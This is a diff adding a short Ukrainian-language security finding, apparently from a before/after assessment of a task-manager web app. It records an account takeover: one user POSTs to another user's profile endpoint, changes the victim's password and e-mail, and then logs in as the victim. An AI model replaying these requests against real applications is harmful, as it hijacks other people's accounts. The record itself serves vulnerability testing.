@@ -1,0 +1,7 @@
+V-03: Захоплення облікового запису через profile_by_id
+phase=before  exploited=yes
+доказ: вхід як dade чужим паролем: успіх (HTTP 302)
+
+Протокол HTTP:
+  [ken змінює профіль dade (user_id=5)] POST http://app:8000/taskManager/profile/5 -> HTTP 200  (зміна пароля й e-mail жертви)
+  [вхід як dade з паролем атакувальника] POST http://app:8000/taskManager/login/ -> HTTP 302  (302 -> /taskManager/ означає успішний вхід)
